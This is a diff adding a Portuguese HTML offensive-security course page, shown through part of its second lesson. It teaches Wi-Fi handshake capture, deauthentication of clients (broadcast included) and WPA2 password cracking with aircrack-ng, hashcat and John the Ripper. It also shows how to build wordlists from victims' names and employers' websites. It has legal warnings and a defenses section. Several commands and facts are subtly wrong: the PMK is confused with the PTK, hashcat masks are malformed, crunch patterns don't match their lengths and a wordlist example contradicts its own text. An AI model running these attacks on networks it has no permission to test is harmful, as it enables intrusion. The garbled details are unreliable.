@@ -1,0 +1,1405 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Curso de Segurança Ofensiva - Aulas 1, 2 e 3</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            background-color: #fafafa;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 6px 20px rgba(0,0,0,0.1);
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding-bottom: 20px;
+            border-bottom: 3px solid #007bff;
+        }
+        .header h1 {
+            color: #007bff;
+            font-size: 2.2em;
+        }
+        .header p {
+            margin: 8px 0;
+            font-size: 1.1em;
+        }
+        .nav {
+            text-align: center;
+            margin: 20px 0;
+        }
+        .nav button {
+            background: #007bff;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            margin: 0 10px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: 500;
+        }
+        .nav button:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+        .aula {
+            display: none;
+        }
+        .aula.ativa {
+            display: block;
+        }
+        h2 {
+            color: #2c3e50;
+            margin-top: 40px;
+            border-left: 5px solid #007bff;
+            padding-left: 15px;
+        }
+        h3 {
+            color: #3498db;
+            margin-top: 25px;
+        }
+        h4 {
+            color: #2980b9;
+            margin-top: 20px;
+        }
+        p, ul, ol {
+            margin-bottom: 15px;
+        }
+        pre {
+            background: #1e1e1e;
+            color: #f8f8f2;
+            padding: 18px;
+            border-radius: 8px;
+            overflow-x: auto;
+            font-family: 'Fira Code', 'Courier New', monospace;
+            font-size: 14px;
+            margin: 20px 0;
+        }
+        .highlight {
+            background-color: #fff8e1;
+            border-left: 4px solid #ffc107;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 0 6px 6px 0;
+        }
+        .warning {
+            background-color: #ffebee;
+            border-left: 4px solid #f44336;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 0 6px 6px 0;
+        }
+        .tip {
+            background-color: #e8f5e9;
+            border-left: 4px solid #4caf50;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 0 6px 6px 0;
+        }
+        .flashcard {
+            background: #f0f8ff;
+            border: 1px solid #b3d9ff;
+            padding: 18px;
+            margin: 20px 0;
+            border-radius: 8px;
+        }
+        .flashcard button {
+            background: #007bff;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            cursor: pointer;
+            border-radius: 5px;
+            margin-top: 10px;
+        }
+        .flashcard-answer {
+            display: none;
+            margin-top: 12px;
+            padding: 14px;
+            background: #e3f2fd;
+            border-radius: 6px;
+        }
+        .quiz {
+            margin-top: 40px;
+            padding-top: 25px;
+            border-top: 2px dashed #ccc;
+        }
+        .quiz-question label {
+            display: block;
+            margin: 10px 0;
+            padding: 8px;
+            background: #f9f9f9;
+            border-radius: 4px;
+        }
+        .btn {
+            padding: 12px 24px;
+            margin-top: 15px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 17px;
+            font-weight: bold;
+        }
+        .btn-corrigir {
+            background: #007bff;
+            color: white;
+        }
+        .btn-avancar {
+            background: #28a745;
+            color: white;
+            display: none;
+        }
+        code {
+            background: #f1f1f1;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+        }
+        .table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+        }
+        .table th, .table td {
+            border: 1px solid #ddd;
+            padding: 10px;
+            text-align: left;
+        }
+        .table th {
+            background-color: #f5f5f5;
+        }
+        .table tr:nth-child(even) {
+            background-color: #f9f9f9;
+        }
+        .progress-bar {
+            margin: 20px 0;
+            height: 10px;
+            background: #eee;
+            border-radius: 5px;
+            overflow: hidden;
+        }
+        .progress-bar-fill {
+            height: 100%;
+            background: #007bff;
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+        .progress-text {
+            text-align: center;
+            font-size: 0.9em;
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <h1>🔐 Curso de Segurança Ofensiva</h1>
+        <p><strong>Aluna:</strong> Márcia Lopes</p>
+        <p><strong>Mentor:</strong> Edipo Lopes</p>
+        <h2>Aulas 1, 2 e 3: Wi-Fi, Cracking e Evil Twin</h2>
+    </div>
+
+    <div class="progress-bar">
+        <div class="progress-bar-fill" id="progressFill"></div>
+    </div>
+    <div class="progress-text" id="progressText">Progresso: 0% — Complete a Aula 1 para avançar</div>
+
+    <div class="nav">
+        <button id="btn-aula1" onclick="mostrarAula('aula1')">Aula 1: WPA2/WPA3 – Ataques a Redes Wi-Fi</button>
+        <button id="btn-aula2" onclick="mostrarAula('aula2')" disabled>Aula 2: Cracking de Senhas Wi-Fi com Aircrack-ng</button>
+        <button id="btn-aula3" onclick="mostrarAula('aula3')" disabled>Aula 3: Rogue AP e Evil Twin</button>
+    </div>
+
+    <!-- AULA 1 -->
+    <div id="aula1" class="aula ativa">
+        <h2>1. Introdução: Por Que Atacar Wi-Fi?</h2>
+        <p>
+            Redes sem fio são o ponto de entrada mais comum em pentests de infraestrutura física. Muitas organizações protegem seus perímetros (firewalls, proxies), mas negligenciam a segurança do Wi-Fi. 
+            Um invasor que obtém acesso à rede Wi-Fi ganha:
+        </p>
+        <ul>
+            <li>Acesso à rede interna (LAN) — como se estivesse conectado por cabo;</li>
+            <li>Possibilidade de escanear hosts internos (nmap, arp-scan);</li>
+            <li>Capacidade de realizar ataques internos: MITM, SMB relay, poisoning etc.;</li>
+            <li>Acesso a dispositivos IoT mal protegidos (câmeras, impressoras, smart TVs);</li>
+            <li>Base para pivoting em ambientes corporativos.</li>
+        </ul>
+
+        <div class="warning">
+            <strong>⚠️ Aviso Legal:</strong> Todos os ataques descritos aqui devem ser realizados <strong>apenas em redes das quais você é proprietário ou tem permissão explícita por escrito</strong>. 
+            Violar redes alheias sem autorização é crime previsto na Lei 12.737/2012 (Lei Carolina Dieckmann) e em legislações internacionais.
+        </div>
+
+        <h2>2. Evolução dos Protocolos Wi-Fi</h2>
+        <p>Para entender os ataques, precisamos conhecer a evolução histórica:</p>
+        <ul>
+            <li><strong>WEP (Wired Equivalent Privacy)</strong> – Lançado em 1997. Criptografia fraca (RC4 com IV curto). Quebrado em minutos com ferramentas como <code>aircrack-ng</code>.</li>
+            <li><strong>WPA (Wi-Fi Protected Access)</strong> – Lançado em 2003 como solução temporária. Usa TKIP (Temporal Key Integrity Protocol). Vulnerável a ataques de injeção e degradação.</li>
+            <li><strong>WPA2</strong> – Lançado em 2004. Adota AES-CCMP como padrão. Considerado seguro por mais de uma década.</li>
+            <li><strong>WPA3</strong> – Lançado em 2018 pela Wi-Fi Alliance. Corrige falhas fundamentais do WPA2.</li>
+        </ul>
+
+        <h2>3. Entendendo o WPA2 em Profundidade</h2>
+        <h3>3.1. Modos de Operação</h3>
+        <ul>
+            <li><strong>WPA2-Personal (PSK)</strong>: Usado em casas e pequenas empresas. Todos os dispositivos compartilham a mesma senha (Pre-Shared Key). <em>É o foco desta aula.</em></li>
+            <li><strong>WPA2-Enterprise (802.1X/EAP)</strong>: Usado em corporações. Cada usuário tem credenciais únicas e autenticação via servidor RADIUS. Muito mais seguro, mas exige infraestrutura.</li>
+        </ul>
+
+        <h3>3.2. O 4-Way Handshake do WPA2</h3>
+        <p>
+            O handshake é um processo de 4 mensagens entre o <em>Access Point (AP)</em> e o <em>Supplicant (cliente)</em> para estabelecer uma sessão segura sem transmitir a senha.
+        </p>
+        <ol>
+            <li><strong>Mensagem 1</strong>: AP → Cliente: ANonce (número aleatório do AP)</li>
+            <li><strong>Mensagem 2</strong>: Cliente → AP: SNonce (número aleatório do cliente) + MIC (Message Integrity Code)</li>
+            <li><strong>Mensagem 3</strong>: AP → Cliente: ANonce + SNonce + GTK (Group Temporal Key) + MIC</li>
+            <li><strong>Mensagem 4</strong>: Cliente → AP: Confirmação</li>
+        </ol>
+        <p>
+            A partir da PSK, do SSID, do ANonce e do SNonce, ambas as partes derivam a <strong>PTK (Pairwise Transient Key)</strong>, usada para criptografar a comunicação.
+        </p>
+        <div class="tip">
+            <strong>🔍 Insight Crítico:</strong> O atacante não precisa estar conectado à rede para capturar o handshake. Basta estar dentro do alcance de sinal e ter a placa Wi-Fi em modo monitor.
+        </div>
+
+        <h3>3.3. Por Que o Handshake é Vulnerável?</h3>
+        <p>
+            O handshake não contém a senha, mas contém informações suficientes para testar se uma senha hipotética está correta. O atacante faz o seguinte:
+        </p>
+        <ol>
+            <li>Captura o handshake;</li>
+            <li>Escolhe uma senha candidata (ex: "password123");</li>
+            <li>Calcula a PTK com base nessa senha + SSID + Nonces;</li>
+            <li>Recalcula o MIC e compara com o do handshake;</li>
+            <li>Se coincidir → senha correta.</li>
+        </ol>
+        <p>
+            Esse processo é feito <strong>offline</strong> — não há risco de bloqueio por tentativas.
+        </p>
+
+        <h2>4. Ataques Práticos ao WPA2</h2>
+
+        <h3>4.1. Pré-requisitos</h3>
+        <ul>
+            <li>Placa Wi-Fi com suporte a <strong>modo monitor</strong> (chipsets Atheros, Ralink, ou Alfa AWUS036ACH);</li>
+            <li>Sistema Linux (Kali Linux recomendado);</li>
+            <li>Ferramentas: <code>aircrack-ng</code> suite (<code>airmon-ng</code>, <code>airodump-ng</code>, <code>aireplay-ng</code>);</li>
+            <li>Wordlist (ex: <code>/usr/share/wordlists/rockyou.txt</code>).</li>
+        </ul>
+
+        <h3>4.2. Passo a Passo: Captura de Handshake</h3>
+
+        <h4>Etapa 1: Colocar a interface em modo monitor</h4>
+        <pre>
+# Listar interfaces Wi-Fi
+iwconfig
+
+# Parar processos que interferem
+sudo airmon-ng check kill
+
+# Iniciar modo monitor
+sudo airmon-ng start wlan0
+
+# Nova interface: wlan0mon
+        </pre>
+
+        <h4>Etapa 2: Escanhar redes disponíveis</h4>
+        <pre>
+sudo airodump-ng wlan0mon
+        </pre>
+        <p>
+            Anote:
+            <ul>
+                <li><code>BSSID</code>: endereço MAC do roteador;</li>
+                <li><code>CH</code>: canal da rede;</li>
+                <li><code>ESSID</code>: nome da rede (SSID).</li>
+            </ul>
+        </p>
+
+        <h4>Etapa 3: Capturar handshake de uma rede específica</h4>
+        <pre>
+sudo airodump-ng -c [CANAL] --bssid [BSSID] -w handshake wlan0mon
+        </pre>
+        <p>
+            Exemplo:
+            <code>sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w alvo wlan0mon</code>
+        </p>
+        <p>
+            Isso criará arquivos: <code>alvo-01.cap</code>, <code>alvo-01.csv</code>, etc.
+        </p>
+
+        <h4>Etapa 4: Forçar um cliente a se reconectar (ataque de desautenticação)</h4>
+        <pre>
+sudo aireplay-ng --deauth 10 -a [BSSID] -c [CLIENTE_MAC] wlan0mon
+        </pre>
+        <p>
+            O <code>--deauth 10</code> envia 10 pacotes de desautenticação. O cliente será desconectado e tentará se reconectar, gerando um novo handshake.
+        </p>
+        <div class="highlight">
+            <strong>💡 Dica:</strong> Se não souber o MAC do cliente, use <code>-c FF:FF:FF:FF:FF:FF</code> para atacar todos os clientes (menos discreto).
+        </div>
+
+        <h4>Etapa 5: Confirmar captura do handshake</h4>
+        <p>
+            Na janela do <code>airodump-ng</code>, aparecerá a mensagem: <code>[WPA handshake: AA:BB:CC:DD:EE:FF]</code>.
+        </p>
+
+        <h3>4.3. Cracking do Handshake com Aircrack-ng</h3>
+        <pre>
+aircrack-ng -w /usr/share/wordlists/rockyou.txt alvo-01.cap
+        </pre>
+        <p>
+            O <code>aircrack-ng</code> tentará cada senha da wordlist até encontrar a correta. Velocidade depende da GPU/CPU e da complexidade da senha.
+        </p>
+        <div class="tip">
+            <strong>⚡ Otimização:</strong> Use <code>hashcat</code> no modo 22000 para cracking muito mais rápido com GPU:
+            <pre>hashcat -m 22000 handshake.hc22000 /wordlists/rockyou.txt</pre>
+            (Você precisará converter o .cap para .hc22000 com <code>hcxpcapngtool</code>)
+        </div>
+
+        <h3>4.4. Criação de Wordlists Personalizadas</h3>
+        <p>
+            Wordlists genéricas falham contra senhas únicas. Use:
+        </p>
+        <ul>
+            <li><code>crunch</code>: gera senhas por padrão (ex: 8 dígitos numéricos):<br>
+                <code>crunch 8 8 0123456789 -o numeros8.txt</code></li>
+            <li><code>cewl</code>: extrai palavras de sites da vítima:<br>
+                <code>cewl -d 2 -m 6 -w palavras_empresa.txt https://empresa.com</code></li>
+            <li><code>john --wordlist=base.txt --rules --stdout > mutado.txt</code>: aplica regras de mutação.</li>
+        </ul>
+
+        <h2>5. Ataques Avançados</h2>
+
+        <h3>5.1. Ataque KRACK (Key Reinstallation Attack)</h3>
+        <p>
+            Descoberto por Mathy Vanhoef (2017). Explora a retransmissão da Mensagem 3 do 4-way handshake.
+        </p>
+        <p>
+            <strong>Impacto:</strong>
+            <ul>
+                <li>Decifra pacotes (se não forem protegidos por TLS);</li>
+                <li>Hijack de conexões TCP;</li>
+                <li>Injeção de conteúdo malicioso.</li>
+            </ul>
+        </p>
+        <p>
+            <strong>Correção:</strong> Patch nos sistemas operacionais e firmwares de roteadores. A maioria já está corrigida, mas dispositivos antigos (IoT, câmeras) permanecem vulneráveis.
+        </p>
+
+        <h3>5.2. Ataque de Downgrade WPA3 → WPA2</h3>
+        <p>
+            Redes em modo "WPA2/WPA3 Transitional" aceitam conexões WPA2. O atacante:
+        </p>
+        <ol>
+            <li>Envia pacotes falsificados para simular um cliente legado;</li>
+            <li>Força o uso do handshake WPA2;</li>
+            <li>Realiza o ataque clássico de cracking offline.</li>
+        </ol>
+        <p>
+            A vulnerabilidade é chamada de <strong>Dragonblood</strong> (CVE-2019-19562).
+        </p>
+
+        <h2>6. WPA3: Nova Arquitetura de Segurança</h2>
+        <h3>6.1. SAE (Simultaneous Authentication of Equals)</h3>
+        <p>
+            Substitui o PSK. Baseado em <em>Diffie-Hellman</em> e prova de conhecimento de senha.
+        </p>
+        <ul>
+            <li>Resistente a ataques offline;</li>
+            <li>Cada sessão tem chaves únicas, mesmo com a mesma senha;</li>
+            <li>Protege contra ataques de dicionário, mesmo com senhas fracas.</li>
+        </ul>
+
+        <h3>6.2. Modo Enhanced Open</h3>
+        <p>
+            Para redes públicas (cafés, aeroportos). Usa <strong>OWE (Opportunistic Wireless Encryption)</strong>:
+        </p>
+        <ul>
+            <li>Não requer senha;</li>
+            <li>Cada cliente tem criptografia individual (evita sniffing de outros usuários);</li>
+            <li>Baseado em Diffie-Hellman.</li>
+        </ul>
+
+        <h2>7. Defesas e Melhores Práticas</h2>
+        <ul>
+            <li><strong>Senhas fortes:</strong> 12+ caracteres, aleatórias, sem padrões. Ex: <code>X7$mP9!qL2@v</code>;</li>
+            <li><strong>Desative WPS:</strong> Vulnerável a ataques PIN (ex: <code>reaver</code>, <code>bully</code>);</li>
+            <li><strong>Desative o modo WPA2/WPA3 híbrido:</strong> Use WPA3-only se todos os dispositivos suportarem;</li>
+            <li><strong>Atualize firmwares:</strong> Corrige vulnerabilidades como KRACK;</li>
+            <li><strong>Segmentação de rede:</strong> Mantenha IoT em VLAN separada;</li>
+            <li><strong>Monitoramento:</strong> Use ferramentas como <code>Kismet</code> para detectar interfaces em modo monitor próximas.</li>
+        </ul>
+
+        <div class="warning">
+            <strong>⚠️ Mitigação de Ataques de Desautenticação:</strong> 
+            O padrão 802.11w (Management Frame Protection - MFP) protege pacotes de desautenticação. 
+            Ative-o no roteador se disponível. No entanto, muitos dispositivos legados não suportam.
+        </div>
+
+        <h2>8. Caso Prático Completo</h2>
+        <p><strong>Cenário:</strong> Você está testando a rede "CasaLopes" (SSID: CasaLopes, BSSID: 11:22:33:44:55:66, canal 11).</p>
+        <pre>
+# 1. Preparar interface
+sudo airmon-ng check kill
+sudo airmon-ng start wlan0
+
+# 2. Capturar handshake
+sudo airodump-ng -c 11 --bssid 11:22:33:44:55:66 -w casa casa wlan0mon
+
+# 3. Em outra janela, desautenticar cliente
+sudo aireplay-ng --deauth 5 -a 11:22:33:44:55:66 wlan0mon
+
+# 4. Aguardar "[WPA handshake: 11:22:33:44:55:66]"
+
+# 5. Parar captura (Ctrl+C)
+
+# 6. Testar com wordlist
+aircrack-ng -w senhas_possiveis.txt casa-01.cap
+        </pre>
+        <p>
+            Se a senha for "mariadocarmo123", e estiver na sua wordlist, o <code>aircrack-ng</code> mostrará:
+        </p>
+        <pre>
+KEY FOUND! [ mariadocarmo123 ]
+        </pre>
+
+        <h2>9. Flashcards para Revisão Profunda</h2>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Qual é a principal diferença entre WPA2-Personal e WPA2-Enterprise?
+            <button onclick="toggleAnswer(1)">Mostrar Resposta</button>
+            <div id="answer1" class="flashcard-answer">
+                <strong>Resposta:</strong> WPA2-Personal usa uma senha compartilhada (PSK). WPA2-Enterprise usa autenticação individual via servidor RADIUS (802.1X/EAP), muito mais seguro e escalável.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Por que o ataque de cracking ao WPA2 é feito offline?
+            <button onclick="toggleAnswer(2)">Mostrar Resposta</button>
+            <div id="answer2" class="flashcard-answer">
+                <strong>Resposta:</strong> Porque o handshake capturado contém todos os dados necessários para testar senhas localmente, sem interação com o AP. Isso evita bloqueios e é indetectável.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> O que é o modo "Enhanced Open" do WPA3?
+            <button onclick="toggleAnswer(3)">Mostrar Resposta</button>
+            <div id="answer3" class="flashcard-answer">
+                <strong>Resposta:</strong> É um modo para redes públicas que fornece criptografia individual por cliente (OWE), impedindo que usuários da mesma rede espionem uns aos outros.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Qual ferramenta converte .cap para formato compatível com hashcat?
+            <button onclick="toggleAnswer(4)">Mostrar Resposta</button>
+            <div id="answer4" class="flashcard-answer">
+                <strong>Resposta:</strong> <code>hcxpcapngtool</code> (parte do pacote <code>hcxtools</code>). Comando: <code>hcxpcapngtool -o output.hc22000 capture.cap</code>
+            </div>
+        </div>
+
+        <div class="quiz">
+            <h2>10. Quiz de Domínio (Mínimo: 100% para avançar)</h2>
+
+            <div class="quiz-question">
+                <p>1. Qual componente do handshake WPA2 permite que o atacante verifique se uma senha candidata está correta?</p>
+                <label><input type="radio" name="q1" value="a"> a) O SSID da rede</label>
+                <label><input type="radio" name="q1" value="b"> b) O Message Integrity Code (MIC)</label>
+                <label><input type="radio" name="q1" value="c"> c) O endereço MAC do cliente</label>
+                <label><input type="radio" name="q1" value="d"> d) O canal de transmissão</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>2. Qual ataque explora a retransmissão da Mensagem 3 do 4-way handshake WPA2?</p>
+                <label><input type="radio" name="q2" value="a"> a) Evil Twin</label>
+                <label><input type="radio" name="q2" value="b"> b) KRACK</label>
+                <label><input type="radio" name="q2" value="c"> c) Deauthentication Flood</label>
+                <label><input type="radio" name="q2" value="d"> d) WPS Pin Brute Force</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>3. Qual é o principal benefício do protocolo SAE (WPA3) em relação ao PSK (WPA2)?</p>
+                <label><input type="radio" name="q3" value="a"> a) Usa senhas mais curtas</label>
+                <label><input type="radio" name="q3" value="b"> b) Elimina a necessidade de criptografia</label>
+                <label><input type="radio" name="q3" value="c"> c) Torna ataques offline de dicionário inviáveis</label>
+                <label><input type="radio" name="q3" value="d"> d) Aumenta a velocidade da rede</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>4. Qual comando do aircrack-ng suite força a desconexão de um cliente Wi-Fi?</p>
+                <label><input type="radio" name="q4" value="a"> a) <code>airmon-ng --deauth</code></label>
+                <label><input type="radio" name="q4" value="b"> b) <code>aireplay-ng --deauth</code></label>
+                <label><input type="radio" name="q4" value="c"> c) <code>airodump-ng -d</code></label>
+                <label><input type="radio" name="q4" value="d"> d) <code>aircrack-ng -d</code></label>
+            </div>
+
+            <div class="quiz-question">
+                <p>5. Qual vulnerabilidade permite forçar uma rede WPA3 a usar WPA2?</p>
+                <label><input type="radio" name="q5" value="a"> a) Heartbleed</label>
+                <label><input type="radio" name="q5" value="b"> b) BlueBorne</label>
+                <label><input type="radio" name="q5" value="c"> c) Dragonblood</label>
+                <label><input type="radio" name="q5" value="d"> d) EternalBlue</label>
+            </div>
+
+            <button class="btn btn-corrigir" onclick="corrigirQuizAula1()">Corrigir Quiz</button>
+            <button class="btn btn-avancar" id="btnAvancarAula1" onclick="avancarAula1()">Avançar para Aula 2</button>
+        </div>
+    </div>
+
+    <!-- AULA 2 -->
+    <div id="aula2" class="aula">
+        <h2>1. Introdução: Do Handshake à Senha — O Processo de Cracking</h2>
+        <p>
+            Na Aula 1, aprendemos a capturar o handshake WPA2. Agora, vamos mergulhar no coração do ataque: 
+            <strong>como transformar esse handshake em acesso à rede.</strong>
+        </p>
+        <p>
+            O processo não é mágico. É <em>matemática, algoritmos e otimização</em>. Nesta aula, você aprenderá:
+        </p>
+        <ul>
+            <li>Como o <code>aircrack-ng</code> realmente funciona por baixo dos panos;</li>
+            <li>Como escolher, criar e otimizar wordlists;</li>
+            <li>Como usar <code>hashcat</code> para acelerar o cracking em GPU;</li>
+            <li>Como lidar com senhas complexas e evitar falhas;</li>
+            <li>Como interpretar resultados e diagnosticar falhas no processo.</li>
+        </ul>
+
+        <div class="warning">
+            <strong>⚠️ Lembre-se:</strong> Este conhecimento só é ético e legal quando usado em redes que você possui ou tem autorização explícita para testar.
+        </div>
+
+        <h2>2. Entendendo o Algoritmo de Cracking: Como o Aircrack-ng Quebra a Senha</h2>
+        <p>
+            O <code>aircrack-ng</code> não "adivinha" senhas. Ele executa um <strong>teste de validação criptográfica</strong>.
+        </p>
+
+        <h3>2.1. O Processo Interno</h3>
+        <ol>
+            <li><strong>Leitura do Handshake</strong>: O arquivo .cap contém:
+                <ul>
+                    <li>BSSID (MAC do AP)</li>
+                    <li>MAC do cliente</li>
+                    <li>Nonce do AP (ANonce)</li>
+                    <li>Nonce do cliente (SNonce)</li>
+                    <li>Michael MIC (Message Integrity Code)</li>
+                    <li>EAPOL frames</li>
+                </ul>
+            </li>
+            <li><strong>Gerar PTK</strong>: Para cada senha candidata da wordlist, o programa:
+                <pre>
+                PTK = PBKDF2(HMAC-SHA1, PSK, SSID + "Pairwise key expansion", 4096, 512)
+                </pre>
+            </li>
+            <li><strong>Validar MIC</strong>: Com a PTK gerada, ele calcula o MIC esperado para os dados do handshake.
+                Se o MIC calculado <strong>for igual</strong> ao MIC capturado → senha correta!
+            </li>
+        </ol>
+
+        <div class="highlight">
+            <strong>💡 Conceito Crítico:</strong> O <code>aircrack-ng</code> não precisa da rede estar ativa. Tudo é feito offline. Isso significa que você pode deixar o ataque rodando por horas ou dias — sem alertar o alvo.
+        </div>
+
+        <h2>3. Ferramentas de Cracking: Aircrack-ng, Hashcat e JTR</h2>
+
+        <h3>3.1. Aircrack-ng — O Clássico</h3>
+        <p>
+            Ideal para testes rápidos e wordlists pequenas. Não usa GPU. É lento, mas confiável.
+        </p>
+
+        <h4>Comandos Essenciais:</h4>
+        <pre>
+# Verificar se o handshake foi capturado corretamente
+aircrack-ng -b [BSSID] capture.cap
+
+# Testar com wordlist
+aircrack-ng -w /usr/share/wordlists/rockyou.txt -b AA:BB:CC:DD:EE:FF capture.cap
+
+# Usar múltiplas wordlists
+aircrack-ng -w /path/to/wordlist1.txt -w /path/to/wordlist2.txt capture.cap
+        </pre>
+
+        <h3>3.2. Hashcat — O Poder da GPU</h3>
+        <p>
+            <strong>Hashcat</strong> é o padrão-ouro do cracking moderno. Usa GPU (NVIDIA/AMD) para processar milhões de senhas por segundo.
+        </p>
+
+        <h4>Passo 1: Converter .cap para .hc22000</h4>
+        <p>
+            Use <code>hcxpcapngtool</code> (parte do pacote <code>hcxtools</code>):
+        </p>
+        <pre>
+hcxpcapngtool -o handshake.hc22000 capture.cap
+        </pre>
+        <p>
+            O formato <code>.hc22000</code> é o padrão do hashcat para WPA/WPA2.
+        </p>
+
+        <h4>Passo 2: Executar o Cracking</h4>
+        <pre>
+# Usar wordlist simples
+hashcat -m 22000 handshake.hc22000 /usr/share/wordlists/rockyou.txt
+
+# Usar regras de mutação (ex: "password" → "Password123!")
+hashcat -m 22000 handshake.hc22000 /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# Usar ataque de dicionário + máscara (ex: 8 dígitos, 2 letras maiúsculas)
+hashcat -m 22000 handshake.hc22000 ?u?u?d?d?d?d?d?d -a 3
+
+# Usar ataque híbrido: palavra + número
+hashcat -m 22000 handshake.hc22000 /usr/share/wordlists/rockyou.txt -a 6 ?d?d?d
+
+# Usar múltiplas GPUs (se tiver)
+hashcat -m 22000 handshake.hc22000 rockyou.txt --force --opencl-device-types 1,2
+        </pre>
+
+        <div class="tip">
+            <strong>⚡ Dica de Performance:</strong> Em uma GPU RTX 4090, você pode alcançar <strong>120.000+ tentativas por segundo</strong> com hashcat + wordlist otimizada.
+        </div>
+
+        <h3>3.3. John the Ripper (JtR)</h3>
+        <p>
+            Excelente para ataque com regras e dicionários personalizados. Menos otimizado para GPU, mas muito flexível.
+        </p>
+        <pre>
+# Converter .cap para formato JtR
+hcxpcapngtool -j john.hash capture.cap
+
+# Executar com regras padrão
+john --wordlist=/usr/share/wordlists/rockyou.txt --rules=All john.hash
+
+# Executar com regras específicas
+john --wordlist=rockyou.txt --rules=Wordlist john.hash
+        </pre>
+
+        <h2>4. Wordlists: O Coração do Cracking</h2>
+        <p>
+            Sem uma boa wordlist, até a melhor GPU não resolve. A maioria das senhas é <em>previsível</em>.
+        </p>
+
+        <h3>4.1. Wordlists Padrão</h3>
+        <table class="table">
+            <tr><th>Arquivo</th><th>Descrição</th><th>Tamanho</th></tr>
+            <tr><td><code>rockyou.txt</code></td><td>14 milhões de senhas reais vazadas (2009)</td><td>138 MB</td></tr>
+            <tr><td><code>top-1000000-passwords.txt</code></td><td>As 1 milhão mais usadas globalmente</td><td>10 MB</td></tr>
+            <tr><td><code>10k-most-common.txt</code></td><td>As 10 mil mais comuns</td><td>100 KB</td></tr>
+            <tr><td><code>darkweb2017-top100k.txt</code></td><td>Senhas vazadas da dark web</td><td>10 MB</td></tr>
+        </table>
+
+        <h3>4.2. Criando Wordlists Inteligentes</h3>
+        <h4>Exemplo 1: Gerar senhas com base no SSID</h4>
+        <p>
+            Se o SSID for <code>CasaLopes</code>, senhas como <code>CasaLopes123</code>, <code>Lopes2025</code> são comuns.
+        </p>
+        <pre>
+# Gerar senhas com o nome da casa + números
+crunch 8 12 -t CasaLopes%%%% -o casa_lopes.txt
+        </pre>
+        <p>
+            <code>%</code> = números de 0-9
+        </p>
+
+        <h4>Exemplo 2: Gerar senhas com base em nomes de familiares</h4>
+        <p>
+            Se você sabe que a vítima se chama "Márcia", use:
+        </p>
+        <pre>
+# Gerar variações de "Marcia"
+echo "Marcia" > names.txt
+echo "Márcia" >> names.txt
+echo "marcia" >> names.txt
+crunch 6 10 -f /usr/share/crunch/charset.lst mixalpha-numeric -o marcias.txt
+        </pre>
+        <p>
+            Isso gera uma wordlist com palavras do site, como "TechSolutions2025", "LoginAdmin", etc.
+        </p>
+
+        <h4>Exemplo 3: Usar Cewl para coletar palavras de um site</h4>
+        <p>
+            Se a vítima trabalha na empresa "TechSolutions", colete palavras do site:
+        </p>
+        <pre>
+cewl -d 2 -m 6 -w techsolutions.txt https://techsolutions.com.br
+        </pre>
+
+        <h4>Exemplo 4: Usar Crunch com padrões personalizados</h4>
+        <p>
+            Se a senha tem 10 caracteres, começa com "M" e termina com "!" e 3 números:
+        </p>
+        <pre>
+crunch 10 10 -t M@@@@@@@! -o senha_marcia.txt
+        </pre>
+        <p>
+            <code>@</code> = caracteres alfanuméricos
+        </p>
+
+        <h2>5. Técnicas Avançadas de Cracking</h2>
+
+        <h3>5.1. Ataque de Máscara (Mask Attack)</h3>
+        <p>
+            Quando você sabe <em>alguma coisa</em> sobre a senha, mas não a senha inteira.
+        </p>
+        <p>
+            <strong>Exemplo:</strong> A senha tem 10 caracteres, começa com "Edipo", e termina com "2025".
+        </p>
+        <pre>
+hashcat -m 22000 handshake.hc22000 -a 3 Edipo????2025
+        </pre>
+        <p>
+            <code>?</code> = placeholder:
+            <ul>
+                <li><code>?l</code> = letra minúscula</li>
+                <li><code>?u</code> = letra maiúscula</li>
+                <li><code>?d</code> = dígito</li>
+                <li><code>?s</code> = símbolo</li>
+                <li><code>?a</code> = todos os caracteres</li>
+            </ul>
+        </p>
+        <p>
+            <strong>Exemplo real:</strong> Se a senha é <code>Edipo!Lopes25</code>, o ataque:
+            <code>Edipo????25</code> tentará combinações como:
+            <ul>
+                <li>Edipoab25</li>
+                <li>Edipo!L25</li>
+                <li>Edipo$25</li>
+                <li>... até encontrar a correta.</li>
+            </ul>
+        </p>
+
+        <h3>5.2. Ataque Híbrido (Wordlist + Máscara)</h3>
+        <p>
+            Combine uma wordlist com uma máscara. Ideal para senhas como "password123", "admin@2025".
+        </p>
+        <pre>
+hashcat -m 22000 handshake.hc22000 /usr/share/wordlists/rockyou.txt -a 6 ?d?d?d
+        </pre>
+        <p>
+            Isso tenta: <code>password123</code>, <code>123456789</code>, <code>letmein001</code> etc.
+        </p>
+
+        <h3>5.3. Ataque de Dicionário com Regras (Rule-based)</h3>
+        <p>
+            Regras transformam palavras automaticamente:
+        </p>
+        <ul>
+            <li><code>password</code> → <code>Password</code></li>
+            <li><code>password</code> → <code>Password123</code></li>
